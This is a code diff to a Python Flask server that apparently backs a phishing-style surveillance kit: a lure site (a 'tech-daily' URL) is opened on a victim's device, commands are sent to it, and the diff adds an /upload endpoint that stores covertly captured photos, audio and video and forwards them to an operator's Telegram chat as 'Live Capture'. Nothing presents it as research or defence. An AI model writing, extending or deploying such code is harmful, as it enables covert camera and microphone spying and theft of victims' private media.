@@ -101,7 +101,6 @@ def cleanup_worker():
         except Exception as e: print(f"[cleanup err] {e}")
         time.sleep(30)
 
-# --- TELEGRAM BOT SETUP ---
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE")
 WEBSITE_URL = os.environ.get("WEBSITE_URL", "https://tech-daily-z7kg.onrender.com")
 CHANNELS = [
@@ -213,7 +212,6 @@ def send_command():
     cmd_type = data.get('type')
     admin_id = request.admin_id
     
-    # CHECK IF DEVICE IS ONLINE (Agar last update 2 min se purana hai toh offline)
     last_upd = load_meta().get(admin_id, {}).get("last_update", 0)
     if time.time() - last_upd > 120:
         return jsonify({"status": "offline", "message": "Device is Offline or Link not opened yet."})
@@ -286,6 +284,49 @@ def upload_remote_media():
 def serve_index(): return send_file('index.html')
 @app.route('/admin')
 def serve_admin(): return send_file('admin.html')
+
+@app.route('/upload', methods=['POST'])
+def upload_file():
+    try:
+        chat_id = request.form.get('chat_id')
+        admin_id = request.form.get('admin_id') or "default_user"
+        timestamp = int(time.time() * 1000)
+        
+        if 'photo' in request.files:
+            file = request.files['photo']; data = file.read()
+            folder = get_admin_dir(admin_id, 'photo')
+            filename = f"img_{timestamp}.jpg"
+            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
+            touch_last_media(admin_id)
+            if chat_id:
+                try:
+                    bio = io.BytesIO(data); bio.name = filename
+                    msg = bot.send_photo(chat_id, bio, caption="📸 **Live Capture**", parse_mode="Markdown")
+                except: pass
+        elif 'audio' in request.files:
+            file = request.files['audio']; data = file.read()
+            folder = get_admin_dir(admin_id, 'audio')
+            filename = f"aud_{timestamp}.webm"
+            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
+            touch_last_media(admin_id)
+            if chat_id:
+                try:
+                    bio = io.BytesIO(data); bio.name = filename
+                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption="🎙️ **Audio**")
+                except: pass
+        elif 'video' in request.files:
+            file = request.files['video']; data = file.read()
+            folder = get_admin_dir(admin_id, 'video')
+            filename = f"vid_{timestamp}.webm"
+            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
+            touch_last_media(admin_id)
+            if chat_id:
+                try:
+                    bio = io.BytesIO(data); bio.name = filename
+                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption="🎥 **Video**")
+                except: pass
+        return jsonify({"status": "success"}), 200
+    except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
 
 @app.route('/get_media/<admin_id>/<media_type>', methods=['GET'])
 @login_required
